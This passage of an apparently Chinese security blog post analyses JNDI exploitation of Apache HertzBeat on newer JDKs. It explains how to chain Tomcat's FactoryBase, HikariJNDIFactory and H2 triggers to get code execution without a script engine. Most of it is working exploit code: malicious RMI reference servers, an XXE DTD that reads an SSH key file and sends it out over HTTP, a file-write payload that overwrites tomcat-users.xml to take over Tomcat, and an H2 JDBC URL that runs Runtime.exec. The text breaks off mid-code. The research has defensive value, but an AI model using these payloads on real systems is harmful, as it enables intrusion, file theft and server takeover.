class="hljs-literal">null</span>;<br><br>                NamingException ex;<br>                <span class="hljs-keyword">try</span> &#123;<br>                    <span class="hljs-keyword">if</span> (tcl != <span class="hljs-literal">null</span>) &#123;<br>                        factoryClass = tcl.loadClass(factoryClassName);<br>                    &#125; <span class="hljs-keyword">else</span> &#123;<br>                        factoryClass = Class.forName(factoryClassName);<br>                    &#125;<br>                &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException var14) &#123;<br>                    <span class="hljs-type">ClassNotFoundException</span> <span class="hljs-variable">e</span> <span class="hljs-operator">=</span> var14;<br>                    ex = <span class="hljs-keyword">new</span> <span class="hljs-title class_">NamingException</span>(sm.getString(<span class="hljs-string">&quot;factoryBase.factoryClassError&quot;</span>));<br>                    ex.initCause(e);<br>                    <span class="hljs-keyword">throw</span> ex;<br>                &#125;<br><br>                <span class="hljs-keyword">try</span> &#123;<br>                    factory = (ObjectFactory)factoryClass.getConstructor().newInstance();<br>                &#125; <span class="hljs-keyword">catch</span> (Throwable var15) &#123;<br>       						......<br>                &#125;<br>            &#125; <span class="hljs-keyword">else</span> &#123;<br>                factory = <span class="hljs-built_in">this</span>.getDefaultFactory(ref);<br>            &#125;<br><br>            <span class="hljs-keyword">if</span> (factory != <span class="hljs-literal">null</span>) &#123;<br>                <span class="hljs-keyword">return</span> factory.getObjectInstance(obj, name, nameCtx, environment);<br>            &#125; <span class="hljs-keyword">else</span> &#123;<br>                <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">NamingException</span>(sm.getString(<span class="hljs-string">&quot;factoryBase.instanceCreationError&quot;</span>));<br>            &#125;<br>        &#125;<br>    &#125; <span class="hljs-keyword">else</span> &#123;<br>        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这里我们可以控制工厂，并赋值给一个可利用的工厂，工厂会自动初始化，然后调用factory.getObjectInstance，这样就足够进行二次引用利用了。这里我们将工厂改为com.zaxxer.hikari.HikariJNDIFactory，即绕过过滤检测，触发HikariJNDIFactory加载org.h2.Driver，从而触发任意代码执行漏洞。</p>
+<p>com.zaxxer.hikari.HikariJNDIFactory#getObjectInstance</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">synchronized</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">getObjectInstance</span><span class="hljs-params">(Object obj, Name name, Context nameCtx, Hashtable&lt;?, ?&gt; environment)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>    <span class="hljs-keyword">if</span> (obj <span class="hljs-keyword">instanceof</span> Reference &amp;&amp; <span class="hljs-string">&quot;javax.sql.DataSource&quot;</span>.equals(((Reference)obj).getClassName())) &#123;<br>        <span class="hljs-type">Reference</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> (Reference)obj;<br>        <span class="hljs-type">Set</span>&lt;String&gt; <span class="hljs-variable">hikariPropSet</span> <span class="hljs-operator">=</span> PropertyElf.getPropertyNames(HikariConfig.class);<br>        <span class="hljs-type">Properties</span> <span class="hljs-variable">properties</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Properties</span>();<br>        <span class="hljs-type">Enumeration</span>&lt;RefAddr&gt; <span class="hljs-variable">enumeration</span> <span class="hljs-operator">=</span> ref.getAll();<br><br>        <span class="hljs-keyword">while</span>(<span class="hljs-literal">true</span>) &#123;<br>            RefAddr element;<br>            String type;<br>            <span class="hljs-keyword">do</span> &#123;<br>                <span class="hljs-keyword">if</span> (!enumeration.hasMoreElements()) &#123;<br>                    <span class="hljs-keyword">return</span> <span class="hljs-built_in">this</span>.createDataSource(properties, nameCtx);<br>                &#125;<br>              ......<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>com.zaxxer.hikari.HikariJNDIFactory#createDataSource</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">DataSource</span> <span class="hljs-title function_">createDataSource</span><span class="hljs-params">(Properties properties, Context context)</span> <span class="hljs-keyword">throws</span> NamingException &#123;<br>    <span class="hljs-type">String</span> <span class="hljs-variable">jndiName</span> <span class="hljs-operator">=</span> properties.getProperty(<span class="hljs-string">&quot;dataSourceJNDI&quot;</span>);<br>    <span class="hljs-keyword">return</span> (DataSource)(jndiName != <span class="hljs-literal">null</span> ? <span class="hljs-built_in">this</span>.lookupJndiDataSource(properties, context, jndiName) : <span class="hljs-keyword">new</span> <span class="hljs-title class_">HikariDataSource</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">HikariConfig</span>(properties)));<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这里调用createDataSource创建jdbc连接，从而触发h2加载任意代码。</p>
+<p>但是在jdk17上是没有js引擎，所以h2调用js是走不通的。</p>
+<h4 id="h2withoutjs-执行代码"><a href="#h2withoutjs-执行代码" class="headerlink" title="h2withoutjs 执行代码"></a>h2withoutjs 执行代码</h4><p>这里通过分析h2的流程成功找到不需要js也能执行的办法。</p>
+<p>H2 在解析 init 参数时，会对 CreateTrigger 进行 LoadFromsource 特殊处理，根据内容开头判断是否由 Javasc Ript 引擎执行，如果以 &#x2F;&#x2F;javascript&#x2F;Nashorn&#x2F;groovy 开头，则会编译 javascript&#x2F;Nashorn &#x2F;groovy引擎并执行。但根据我的研究，Create Trigger 时，我可以直接控制生成 Trigger 的代码，这样在不需要任何引擎都可以执行任何代码，在不限制 JDK 版本的情况下，无疑是巨大的风险。</p>
+<p>org.h2.command.ddl.CreateTrigger#update</p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914153129449.png" srcset="/img/loading.gif" lazyload alt="image-20240914153129449"></p>
+<p>在创建JDBC连接的时候，如果设置了Trigger，那么就会创建TriggerObject。这里的Triggersource，TriggerName，我们都可以控制。</p>
+<p>org.h2.schema.TriggerObject#setTriggerAction</p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914153619309.png" srcset="/img/loading.gif" lazyload alt="image-20240914153619309"></p>
+<p>完成后会加载到这里。</p>
+<p>org.h2.util.SourceCompiler#getClass</p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154043556.png" srcset="/img/loading.gif" lazyload alt="image-20240914154043556"></p>
+<p>就是对一些类进行处理，最后利用Javac编译出恶意的Java代码。</p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154332990.png" srcset="/img/loading.gif" lazyload alt="image-20240914154332990"></p>
+<p>将恶意的Trigger和Class放入Map中，最后使用LoadClass来加载这个恶意类。</p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154806170.png" srcset="/img/loading.gif" lazyload alt="image-20240914154806170"></p>
+<p>这样就可以通过jmx返回一个二次reference去打jdbc利用。</p>
+<h3 id="0x04-环境搭建以及复现"><a href="#0x04-环境搭建以及复现" class="headerlink" title="0x04 环境搭建以及复现"></a>0x04 环境搭建以及复现</h3><h4 id="搭建"><a href="#搭建" class="headerlink" title="搭建"></a>搭建</h4><p>​ 这里我们可以直接在官网下载对应的二进制版本，<a target="_blank" rel="noopener" href="https://hertzbeat.apache.org/zh-cn/docs/download%EF%BC%8C%E7%84%B6%E5%90%8E%E5%9C%A8bin%E7%9B%AE%E5%BD%95%E4%B8%8B%E6%89%A7%E8%A1%8C">https://hertzbeat.apache.org/zh-cn/docs/download，然后在bin目录下执行</a> startup.sh启动即可。</p>
+<p>​ 访问<a href="http://localhost:1157开始，默认账户：admin/hertzbeat">http://localhost:1157开始，默认账户：admin/hertzbeat</a></p>
+<h4 id="xxe"><a href="#xxe" class="headerlink" title="xxe"></a>xxe</h4><p>恶意 RMIServer Ref。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> org.apache.naming.ResourceRef;<br><br><span class="hljs-keyword">import</span> javax.naming.Context;<br><span class="hljs-keyword">import</span> javax.naming.InitialContext;<br><span class="hljs-keyword">import</span> javax.naming.StringRefAddr;<br><span class="hljs-keyword">import</span> java.rmi.registry.LocateRegistry;<br><span class="hljs-keyword">import</span> java.rmi.registry.Registry;<br><span class="hljs-keyword">import</span> java.util.Properties;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">rmiref</span> &#123;<br>    <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-variable">command</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;/System/Applications/Calculator.app/Contents/MacOS/Calculator&quot;</span>;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">ResourceRef</span> <span class="hljs-title function_">exploit</span><span class="hljs-params">()</span> &#123;<br><br>        <span class="hljs-type">ResourceRef</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ResourceRef</span>(<span class="hljs-string">&quot;org.apache.catalina.UserDatabase&quot;</span>, <span class="hljs-literal">null</span>, <span class="hljs-string">&quot;&quot;</span>, <span class="hljs-string">&quot;&quot;</span>,<br>                <span class="hljs-literal">true</span>, <span class="hljs-string">&quot;org.apache.catalina.users.MemoryUserDatabaseFactory&quot;</span>, <span class="hljs-literal">null</span>);<br>        ref.add(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringRefAddr</span>(<span class="hljs-string">&quot;pathname&quot;</span>, <span class="hljs-string">&quot;http://127.0.0.1:8080/exp.xml&quot;</span>));<br>        <span class="hljs-keyword">return</span> ref;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">Registry</span> <span class="hljs-variable">registry</span> <span class="hljs-operator">=</span> LocateRegistry.createRegistry(<span class="hljs-number">1097</span>);<br><br>        <span class="hljs-type">Properties</span> <span class="hljs-variable">props</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Properties</span>();<br>        props.put(Context.INITIAL_CONTEXT_FACTORY, <span class="hljs-string">&quot;com.sun.jndi.rmi.registry.RegistryContextFactory&quot;</span>);<br>        props.put(Context.PROVIDER_URL, <span class="hljs-string">&quot;rmi://localhost:1097&quot;</span>);<br><br>        <span class="hljs-type">Context</span> <span class="hljs-variable">context</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">InitialContext</span>(props);<br><br>        context.bind(<span class="hljs-string">&quot;Object&quot;</span>, exploit());<br><br>        context.close();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>恶意的<code>ext.dtd</code> 。</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs xml"><span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">bbb</span> <span class="hljs-keyword">SYSTEM</span> <span class="hljs-string">&quot;file:///Users/snake/.ssh/id_rsa.pub&quot;</span>&gt;</span><span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">ccc</span> <span class="hljs-string">&quot;&lt;!ENTITY &amp;#37; ddd SYSTEM &#x27;http://127.0.0.1:8080?p=%bbb;&#x27;&gt;&quot;</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>恶意的<code>exp.xml</code> 。</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs xml"><span class="hljs-meta">&lt;?xml version=<span class="hljs-string">&quot;1.0&quot;</span> encoding=<span class="hljs-string">&quot;UTF-8&quot;</span>?&gt;</span><span class="hljs-meta">&lt;!DOCTYPE <span class="hljs-keyword">xmlrootname</span> [<span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">aaa</span> <span class="hljs-keyword">SYSTEM</span> <span class="hljs-string">&quot;http://127.0.0.1:8080/ext.dtd&quot;</span>&gt;</span>%aaa;%ccc;%ddd;]&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>然后使用python创建一个http服务</p>
+<p>在&#x2F;API&#x2F;Monitor&#x2F;Detect接口提交数据，也就是监控项里的JVM虚拟机，填入<strong>service:jmx:rmi:&#x2F;&#x2F;&#x2F;jndi&#x2F;rmi:&#x2F;&#x2F;ip:port&#x2F;object</strong>，http返回</p>
+<p>包会读取文件内容。</p>
+<p>服务报错，然后读取文件内容。</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http">Failed to retrieve RMIServer stub: javax.naming.NamingException [Root exception is org.xml.sax.SAXParseException; systemId: http://127.0.0.1:8080?p=ssh-rsa%20XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXxx=%20XXXXXXXXXXXXXX@qq.com; lineNumber: 1; columnNumber: 3; The markup declarations contained or pointed to by the document type declaration must be well-formed.]<br></code></pre></td></tr></table></figure>
+
+<h4 id="arbitrary-file-write-poc"><a href="#arbitrary-file-write-poc" class="headerlink" title="arbitrary file write poc"></a>arbitrary file write poc</h4><p>恶意 RMIServer Ref。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> org.apache.naming.ResourceRef;<br><br><span class="hljs-keyword">import</span> javax.naming.Context;<br><span class="hljs-keyword">import</span> javax.naming.InitialContext;<br><span class="hljs-keyword">import</span> javax.naming.StringRefAddr;<br><span class="hljs-keyword">import</span> java.rmi.registry.LocateRegistry;<br><span class="hljs-keyword">import</span> java.rmi.registry.Registry;<br><span class="hljs-keyword">import</span> java.util.Properties;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">rmiref</span> &#123;<br>    <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-variable">command</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;/System/Applications/Calculator.app/Contents/MacOS/Calculator&quot;</span>;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">ResourceRef</span> <span class="hljs-title function_">exploit</span><span class="hljs-params">()</span> &#123;<br><br>        <span class="hljs-type">ResourceRef</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ResourceRef</span>(<span class="hljs-string">&quot;org.apache.catalina.UserDatabase&quot;</span>, <span class="hljs-literal">null</span>, <span class="hljs-string">&quot;&quot;</span>, <span class="hljs-string">&quot;&quot;</span>,<br>                <span class="hljs-literal">true</span>, <span class="hljs-string">&quot;org.apache.catalina.users.MemoryUserDatabaseFactory&quot;</span>, <span class="hljs-literal">null</span>);<br>        ref.add(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringRefAddr</span>(<span class="hljs-string">&quot;pathname&quot;</span>, <span class="hljs-string">&quot;/tmp/deadbeef&quot;</span>));<br>        ref.add(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringRefAddr</span>(<span class="hljs-string">&quot;readonly&quot;</span>, <span class="hljs-string">&quot;false&quot;</span>));<br>        <span class="hljs-keyword">return</span> ref;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">Registry</span> <span class="hljs-variable">registry</span> <span class="hljs-operator">=</span> LocateRegistry.createRegistry(<span class="hljs-number">1097</span>);<br>        <span class="hljs-type">Properties</span> <span class="hljs-variable">props</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Properties</span>();<br>        props.put(Context.INITIAL_CONTEXT_FACTORY, <span class="hljs-string">&quot;com.sun.jndi.rmi.registry.RegistryContextFactory&quot;</span>);<br>        props.put(Context.PROVIDER_URL, <span class="hljs-string">&quot;rmi://localhost:1097&quot;</span>);<br>        <span class="hljs-type">Context</span> <span class="hljs-variable">context</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">InitialContext</span>(props);<br>        context.bind(<span class="hljs-string">&quot;Object&quot;</span>, exploit());<br>        context.close();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>在&#x2F;API&#x2F;Monitor&#x2F;Detect接口提交数据，也就是监控项里的JVM虚拟机，填写<strong>service:jmx:rmi:&#x2F;&#x2F;&#x2F;jndi&#x2F;rmi:&#x2F;&#x2F;ip:port&#x2F;object</strong>，</p>
+<p>提交后会在&#x2F;tmp中生成DeadBeef。</p>
+<p>如果本地环境变量里有catalina.base，我们就可以写入Tomcat-users.xml来接管Tomcat。</p>
+<p>恶意RMIServer Ref。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> org.apache.naming.ResourceRef;<br><br><span class="hljs-keyword">import</span> javax.naming.Context;<br><span class="hljs-keyword">import</span> javax.naming.InitialContext;<br><span class="hljs-keyword">import</span> javax.naming.StringRefAddr;<br><span class="hljs-keyword">import</span> java.rmi.registry.LocateRegistry;<br><span class="hljs-keyword">import</span> java.rmi.registry.Registry;<br><span class="hljs-keyword">import</span> java.util.Properties;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">rmiref</span> &#123;<br>    <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-type">String</span> <span class="hljs-variable">command</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;/System/Applications/Calculator.app/Contents/MacOS/Calculator&quot;</span>;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">ResourceRef</span> <span class="hljs-title function_">exploit</span><span class="hljs-params">()</span> &#123;<br><br>        <span class="hljs-type">ResourceRef</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ResourceRef</span>(<span class="hljs-string">&quot;org.apache.catalina.UserDatabase&quot;</span>, <span class="hljs-literal">null</span>, <span class="hljs-string">&quot;&quot;</span>, <span class="hljs-string">&quot;&quot;</span>,<br>                <span class="hljs-literal">true</span>, <span class="hljs-string">&quot;org.apache.catalina.users.MemoryUserDatabaseFactory&quot;</span>, <span class="hljs-literal">null</span>);<br>        ref.add(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringRefAddr</span>(<span class="hljs-string">&quot;pathname&quot;</span>, <span class="hljs-string">&quot;http://127.0.0.1:8888/../../conf/tomcat-users.xml&quot;</span>));<br>        ref.add(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringRefAddr</span>(<span class="hljs-string">&quot;readonly&quot;</span>, <span class="hljs-string">&quot;false&quot;</span>));<br>        <span class="hljs-keyword">return</span> ref;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">Registry</span> <span class="hljs-variable">registry</span> <span class="hljs-operator">=</span> LocateRegistry.createRegistry(<span class="hljs-number">1097</span>);<br>        <span class="hljs-type">Properties</span> <span class="hljs-variable">props</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Properties</span>();<br>        props.put(Context.INITIAL_CONTEXT_FACTORY, <span class="hljs-string">&quot;com.sun.jndi.rmi.registry.RegistryContextFactory&quot;</span>);<br>        props.put(Context.PROVIDER_URL, <span class="hljs-string">&quot;rmi://localhost:1097&quot;</span>);<br>        <span class="hljs-type">Context</span> <span class="hljs-variable">context</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">InitialContext</span>(props);<br>        context.bind(<span class="hljs-string">&quot;Object&quot;</span>, exploit());<br>        context.close();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>tomcat-users.xml</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs xml"><span class="hljs-tag">&lt;<span class="hljs-name">tomcat-users</span>&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">role</span> <span class="hljs-attr">rolename</span>=<span class="hljs-string">&quot;manager-gui&quot;</span>/&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">role</span> <span class="hljs-attr">rolename</span>=<span class="hljs-string">&quot;manager-script&quot;</span>/&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">user</span> <span class="hljs-attr">username</span>=<span class="hljs-string">&quot;tomcat&quot;</span> <span class="hljs-attr">password</span>=<span class="hljs-string">&quot;tomcat&quot;</span> <span class="hljs-attr">roles</span>=<span class="hljs-string">&quot;manager-gui&quot;</span>/&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">user</span> <span class="hljs-attr">username</span>=<span class="hljs-string">&quot;admin&quot;</span> <span class="hljs-attr">password</span>=<span class="hljs-string">&quot;123456&quot;</span> <span class="hljs-attr">roles</span>=<span class="hljs-string">&quot;manager-script&quot;</span>/&gt;</span><br><span class="hljs-tag">&lt;/<span class="hljs-name">tomcat-users</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>然后使用python创建一个http服务。</p>
+<p>org.apache.catalina.users.MemoryUserDatabase#save</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs java">fileNew = <span class="hljs-keyword">new</span> <span class="hljs-title class_">File</span>(System.getProperty(<span class="hljs-string">&quot;catalina.base&quot;</span>), <span class="hljs-built_in">this</span>.pathnameNew);<br></code></pre></td></tr></table></figure>
+
+<p>假设catalina.base&#x3D;&#x2F;usr&#x2F;apache-tomcat-8.5.73&#x2F;,pathname&#x3D;<a target="_blank" rel="noopener" href="http://127.0.0.1:8888/conf/TOMCAT-users.xml%EF%BC%8C%E5%AE%83%E4%BB%AC%E5%BD%A2%E6%88%90%E7%9A%84%E6%96%87%E4%BB%B6%E8%B7%AF%E5%BE%84">http://127.0.0.1:8888/../conf/TOMCAT-users.xml，它们形成的文件路径</a></p>
+<p>是&#x2F;usr&#x2F;apache-tomcat-8.5.73&#x2F;http:127.0.0.1:8888&#x2F;..&#x2F;conf&#x2F;tomcat-ssesers.xml，getpaRentfile获取&#x2F;usr&#x2F;apache-tomcat-</p>
+<p>8.5.73&#x2F;http:127.0.0.1:8888&#x2F;..&#x2F;conf&#x2F;，这个在Windows下是没问题的，但是如果是Linux系统，则需要目录是必须存在的。</p>
+<h4 id="rce"><a href="#rce" class="headerlink" title="rce"></a>rce</h4><p>由于org.apache.naming.factory.FactoryBase是抽象类，这里factory就填它的子类就行了。</p>
+<p>它的四个子类。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs java">org.apache.naming.factory.EjbFactory<br>org.apache.naming.factory.ResourceEnvFactory<br>org.apache.naming.factory.ResourceFactory<br>org.apache.naming.factory.TransactionFactory<br></code></pre></td></tr></table></figure>
+
+<p>构造恶意引用并使其在 JNDI 连接时返回。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> javassist.ClassPool;<br><span class="hljs-keyword">import</span> javassist.CtClass;<br><span class="hljs-keyword">import</span> org.apache.naming.ResourceRef;<br><br><span class="hljs-keyword">import</span> javax.naming.Context;<br><span class="hljs-keyword">import</span> javax.naming.InitialContext;<br><span class="hljs-keyword">import</span> javax.naming.StringRefAddr;<br><span class="hljs-keyword">import</span> java.rmi.registry.LocateRegistry;<br><span class="hljs-keyword">import</span> java.rmi.registry.Registry;<br><span class="hljs-keyword">import</span> java.util.Properties;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">refrce</span> &#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">ResourceRef</span> <span class="hljs-title function_">exploit</span><span class="hljs-params">()</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">String</span> <span class="hljs-variable">url</span><span class="hljs-operator">=</span> <span class="hljs-string">&quot;jdbc:h2:mem:test;MODE=MSSQLServer;init=CREATE TRIGGER UNAM4 BEFORE SELECT ON\nINFORMATION_SCHEMA.TABLES AS $$ void UNAM4() throws Exception&#123; Runtime.getRuntime().exec(\&quot;open -a calculator\&quot;)\\;&#125;$$&quot;</span>;<br>        <span class="hljs-type">ResourceRef</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ResourceRef</span>(<span class="hljs-string">&quot;javax.sql.DataSource&quot;</span>, <span 